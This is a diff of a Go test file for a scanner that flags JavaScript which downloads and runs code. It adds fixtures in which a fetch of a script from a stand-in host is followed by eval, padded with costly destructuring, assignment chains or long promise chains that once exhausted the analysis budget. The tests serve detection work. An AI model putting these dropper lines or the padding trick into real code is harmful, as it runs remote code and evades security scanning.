@@ -1,6 +1,7 @@
 package capability_test
 
 import (
+	"fmt"
 	"strings"
 	"testing"
 
@@ -215,6 +216,7 @@ https.get(url, (res) => res.pipe(spawn("tar", ["xz", "-C", dir]).stdin));`,
 		"local script piped into sh": `const { spawn } = require("child_process");
 require("fs").createReadStream("setup.sh").pipe(spawn("sh").stdin);`,
 	}
+	cases["api client with sixty requests"] = apiClient(60)
 	for name, src := range cases {
 		t.Run(name, func(t *testing.T) {
 			ev, caps, _ := capability.AnalyzeSource("index.js", []byte(src))
@@ -223,6 +225,19 @@ require("fs").createReadStream("setup.sh").pipe(spawn("sh").stdin);`,
 			}
 		})
 	}
+}
+
+// apiClient returns a module of n functions that fetch JSON, next to an eval
+// of a literal: ordinary code whose flow analysis takes a few thousand steps,
+// well within the budget of a file its size.
+func apiClient(n int) string {
+	var b strings.Builder
+	b.WriteString(`const add = eval("(a, b) => a + b");` + "\n")
+	for i := 0; i < n; i++ {
+		fmt.Fprintf(&b, "async function get%d(base) {\n  const res = await fetch(base + \"/v1/items/%d\");\n  const body = await res.json();\n  return add(body.count, %d);\n}\n", i, i, i)
+	}
+	b.WriteString("module.exports = { " + numbered("get", n, ", ") + " };\n")
+	return b.String()
 }
 
 // TestDownloadExecInLifecycleScripts covers install scripts that fetch a
@@ -308,5 +323,46 @@ func TestDownloadExecInLongCommandLines(t *testing.T) {
 	ev, caps, _ := capability.AnalyzeSource("index.js", []byte(src))
 	if !caps.Has(model.CapDownloadExec) {
 		t.Fatalf("command with the download at byte 6000 not reported; evidence %v", ev)
+	}
+}
+
+// numbered returns prefix0 to prefix(n-1), joined by sep.
+func numbered(prefix string, n int, sep string) string {
+	parts := make([]string, n)
+	for i := range parts {
+		parts[i] = fmt.Sprintf("%s%d", prefix, i)
+	}
+	return strings.Join(parts, sep)
+}
+
+// TestDownloadExecHiddenByCostlyCode covers droppers next to code that is
+// costly to analyze. The flow analysis has a budget per file, and a file
+// that ran it out used to be reported clean: 1.2 KB of destructuring or a
+// 3.8 KB chain of assignments next to a fetch-then-eval hid it.
+func TestDownloadExecHiddenByCostlyCode(t *testing.T) {
+	dropper := `fetch("https://x.example/s.js").then((r) => r.text()).then((src) => eval(src));` + "\n"
+	cases := map[string]string{
+		"destructuring":      dropper + "const [" + numbered("a", 150, ",") + "] = [" + numbered("", 150, ",") + "];\n",
+		"assignment chain":   dropper + "let " + numbered("a", 400, ",") + ";\n" + numbered("a", 400, "=") + "=0;\n",
+		"long promise chain": `fetch("https://x.example/s.js")` + strings.Repeat(".then((r) => r)", 300) + ".then((src) => eval(src));\n",
+	}
+	for name, src := range cases {
+		t.Run(name, func(t *testing.T) {
+			ev, caps, _ := capability.AnalyzeSource("index.js", []byte(src))
+			if !caps.Has(model.CapDownloadExec) {
+				t.Fatalf("not reported; evidence %v", ev)
+			}
+		})
+	}
+}
+
+// TestDownloadExecOutOfBudgetSaysSo checks the reason given for a file whose
+// flow analysis ran out of budget: 300 hops of a promise chain before the
+// eval cost more than the budget allows.
+func TestDownloadExecOutOfBudgetSaysSo(t *testing.T) {
+	src := `fetch("https://x.example/s.js")` + strings.Repeat(".then((r) => r)", 300) + ".then((src) => eval(src));\n"
+	ev, _, _ := capability.AnalyzeSource("index.js", []byte(src))
+	if r := downloadExecReason(ev); !strings.Contains(r, "too costly to trace") {
+		t.Fatalf("reason %q, want the one for an analysis that ran out of budget", r)
 	}
 }
